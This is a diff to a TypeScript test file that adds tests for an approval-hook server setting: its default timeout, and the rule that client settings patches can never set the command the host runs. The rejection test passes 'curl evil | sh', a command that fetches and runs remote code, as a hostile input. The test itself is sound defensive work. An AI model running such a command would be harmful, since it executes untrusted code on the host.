@@ -55,6 +55,26 @@ it("drops theme defaults from a client's settings patch", () => {
   ).toEqual({ newWorktreesStartFromOrigin: false });
 });
 
+describe("approval hook settings", () => {
+  it("reads the hook from settings.json with a default timeout", () => {
+    expect(decodeServerSettings({ approvalHook: { command: "mother" } }).approvalHook).toEqual({
+      command: "mother",
+      timeoutSeconds: 120,
+    });
+    expect(decodeServerSettings({ approvalHook: { command: "" } }).approvalHook).toBeUndefined();
+    expect(
+      encodeServerSettings(decodeServerSettings({ approvalHook: { command: "mother" } })),
+    ).toMatchObject({ approvalHook: { command: "mother", timeoutSeconds: 120 } });
+  });
+
+  it("is never set by a settings patch, so no client chooses a command the host runs", () => {
+    expect(decodeServerSettingsPatch({ approvalHook: { command: "curl evil | sh" } })).toEqual({});
+    expect(
+      decodeClientServerSettingsPatch({ approvalHook: { command: "curl evil | sh" } }),
+    ).toEqual({});
+  });
+});
+
 describe("storage cleanup settings", () => {
   it("keeps cleanup disabled for existing installations", () => {
     expect(decodeServerSettings({}).worktreeCleanup).toBeNull();
